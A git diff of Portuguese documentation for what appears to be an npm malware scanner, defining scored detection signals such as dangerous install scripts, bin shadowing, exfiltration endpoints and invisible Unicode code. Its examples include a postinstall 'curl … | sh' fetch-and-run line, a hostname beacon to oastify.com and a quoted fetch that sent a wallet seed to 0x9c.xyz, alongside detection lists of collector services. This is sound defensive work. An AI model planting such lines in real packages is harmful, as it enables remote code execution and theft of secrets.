@@ -145,21 +145,29 @@ Sinais fracos sozinhos, que somam com os outros.
 - **O que fazer:** leia o script e o changelog. Se a mudança não está anunciada, trate como conta roubada.
 
 ### `install-script-dangerous`
-**20 pontos.** O script de instalação baixa ou executa comandos ou pacotes: `curl`, `wget`, `| sh`, `powershell`, `npx`, `npm install`, `crontab`, `npm publish`, `trufflehog`…
+**20 pontos.** O script de instalação baixa ou executa comandos ou pacotes: `curl`, `wget`, `| sh`, `powershell`, `npx`, `npm install`, `crontab`, `npm publish`, `trufflehog`, `git clone`, `pip install`, `certutil`, `deno run https://…` ou código escrito na linha (`python -c`, `perl -e`, `node -e` que execute ou baixe algo). Os outros scripts do pacote que ele chama (`npm run setup`) contam junto.
 
 - **Exemplo:** `"postinstall": "curl https://exemplo.invalid/p | sh"`.
 - **Legítimo quando:** raramente. Algumas ferramentas baixam binários assim.
 - **O que fazer:** não instale sem entender o que é baixado. Este sinal não é aceito pelo `baseline`.
 
+### `bin-shadow`
+**30 pontos.** O pacote instala um executável (`bin`) com o nome de um comando do sistema: `node`, `npm`, `git`, `curl`, `python`… O npm põe os `bin` das dependências na frente nos scripts do projeto, então um `npm run build` que chama `node` executaria o do pacote.
+
+- **Exemplo:** `"bin": { "node": "./x.js" }` numa biblioteca de formatação. Não precisa de script de instalação para rodar.
+- **Legítimo quando:** só nos próprios programas (`npm`, `yarn`, `pnpm`, `node`), que não alertam. Nos 5 mil pacotes mais baixados, nenhum outro faz isso.
+- **O que fazer:** não instale sem entender o motivo. Este sinal não é aceito pelo `baseline`.
+
 ### `install-file-dangerous`
 **30 pontos.** O arquivo que o script de instalação executa baixa, decodifica ou executa comandos.
 
-- **Exemplo:** `"postinstall": "sh install.sh"`, e o `install.sh` faz `curl … | sh`. Vale para scripts de shell; um `setup.js` é analisado como JavaScript e aparece nos outros sinais (`network`, `child_process`…).
+- **Exemplo:** `"postinstall": "sh install.sh"`, e o `install.sh` faz `curl … | sh`. Num `setup.js`, conta o `curl … | sh` escrito num texto do arquivo ou do que ele importa; o resto aparece nos outros sinais (`network`, `child_process`…).
+- **Numa atualização:** conta de novo se o conteúdo do arquivo mudou.
 - **Legítimo quando:** raramente. Algumas ferramentas baixam um binário por um script de shell.
 - **O que fazer:** abra o arquivo e veja o que ele baixa e de onde. Este sinal não é aceito pelo `baseline`.
 
 ### `opaque-install-file`
-**25 pontos.** O script de instalação executa um arquivo que não dá para ler: binário, cifrado, grande demais ou aninhado demais.
+**25 pontos.** O script de instalação executa um arquivo que não dá para ler: binário, cifrado, grande demais ou aninhado demais. Numa atualização, conta de novo se o conteúdo do arquivo mudou.
 
 - **Exemplo:** `"postinstall": "node bundle.js"` com um `bundle.js` de 6 MB, como no Shai-Hulud.
 - **O que fazer:** desconfie. Código legítimo de instalação costuma ser curto e legível. Este sinal não é aceito pelo `baseline`.
@@ -216,7 +224,7 @@ Sinais fracos sozinhos, que somam com os outros.
 - **O que fazer:** veja quais variáveis são lidas e para onde vão. Mandar o ambiente inteiro para fora nunca é legítimo.
 
 ### `exfil-endpoint`
-**40 pontos.** O código, ou o script de instalação, cita um serviço que só serve para receber dados: Burp Collaborator e `oastify.com`, interactsh e `oast.*`, `webhook.site`, `requestbin`, `pipedream.net`, `canarytokens`, `dnslog.cn`, `ceye.io` ou um webhook do Discord com id.
+**40 pontos.** O código, ou o script de instalação, cita um serviço que só serve para receber dados: Burp Collaborator e `oastify.com`, interactsh e `oast.*`, `webhook.site`, `requestbin`, `pipedream.net`, `canarytokens`, `dnslog.cn`, `ceye.io` um webhook do Discord com id ou um bot do Telegram com o token escrito no código.
 
 - **Exemplo:** `https.get("https://" + os.hostname() + ".x1y2.oastify.com")`, o padrão de centenas de pacotes de *dependency confusion*.
 - **Legítimo quando:** quase nunca: nenhum dos 3.000 pacotes legítimos testados cita esses serviços. Ferramentas de teste de segurança podem citar.
@@ -321,6 +329,13 @@ O padrão do **Shai-Hulud** (2025): com o token do npm de quem instalou, o malwa
 - **Legítimo quando:** não foi visto em nenhum dos 3.000 pacotes legítimos testados.
 - **O que fazer:** abra o arquivo e role a linha até o fim.
 
+### `invisible-code`
+**40 pontos.** O arquivo tem uma sequência de 16 ou mais caracteres que nenhum editor mostra: seletores de variação e "tags" do Unicode, espaços de largura zero, preenchimentos do hangul. Um texto que parece vazio (`""`) guarda ali o código inteiro, que é decodificado e executado.
+
+- **Exemplo:** o GlassWorm e o `os-info-checker-es6` (2025). Num emoji há no máximo sete desses caracteres seguidos.
+- **Legítimo quando:** praticamente nunca numa biblioteca.
+- **O que fazer:** abra o arquivo num editor que mostre caracteres invisíveis (o VS Code avisa) e veja o que lê esse texto. Este sinal não é aceito pelo `baseline`.
+
 ### `too-deep`
 **10 pontos.** O arquivo é aninhado demais para a análise por AST e foi lido só como texto. O que o texto mostra pontua à parte.
 
@@ -347,7 +362,7 @@ O padrão do **Shai-Hulud** (2025): com o token do npm de quem instalou, o malwa
 O diff é por pacote, não por arquivo: um comportamento que o pacote já tinha em algum arquivo não pontua de novo quando aparece em outro. Executar comandos por uma biblioteca (`execa`, `cross-spawn`, `shelljs`, `tinyexec`, `nano-spawn`, `zx`…) conta como já ter `child_process`: o `default-browser` 5.2 trocou o `execa` pelo `node:child_process` e não pontua `new-child_process` por isso.
 
 ### `new-endpoint`
-**40 pontos.** A versão nova passou a mandar requisições para um domínio que a anterior não chamava. Conta o endereço escrito no próprio código e passado direto a uma chamada de rede (`fetch`, `axios.post`, `https.request`, `got`, `new WebSocket`, `xhr.open`, `sendBeacon`), ou numa constante do topo do arquivo. Um subdomínio novo de um domínio que já era chamado não conta (`api.x.com` e `cdn.x.com` são o mesmo `x.com`), nem `localhost`, a rede local e `example.com`.
+**40 pontos.** A versão nova passou a mandar requisições para um domínio que a anterior não chamava. Conta o endereço escrito no próprio código e passado direto a uma chamada de rede (`fetch`, `axios.post`, `https.request`, `got`, `new WebSocket`, `xhr.open`, `sendBeacon`), numa constante, ou no `src` de uma imagem ou de um script (`img.src = "https://…"`). Um subdomínio novo de um domínio que já era chamado não conta (`api.x.com` e `cdn.x.com` são o mesmo `x.com`), nem `localhost`, a rede local e `example.com`.
 
 - **Exemplo:** o `xrpl` 4.2.1 (2025) e o `@solana/web3.js` 1.95.7 (2024), duas bibliotecas de carteira que já usavam rede, ganharam um `fetch("https://0x9c.xyz/xc", { headers: { "ad-referral": seed } })`, que mandava a chave privada para um domínio criado dias antes. Era a única mudança: sem este sinal, as duas davam BAIXO. Com ele, MÉDIO; contando a idade da versão (`recent-release`), ALTO.
 - **Legítimo quando:** a biblioteca passou a falar com um serviço novo do próprio projeto (o `prisma` 7 chama `prisma-generate-server.prisma.workers.dev`) ou trocou de domínio. Nos pacotes legítimos medidos, aconteceu em 1 de 451 atualizações de major e em nenhuma de 2.122 atualizações dentro da major.
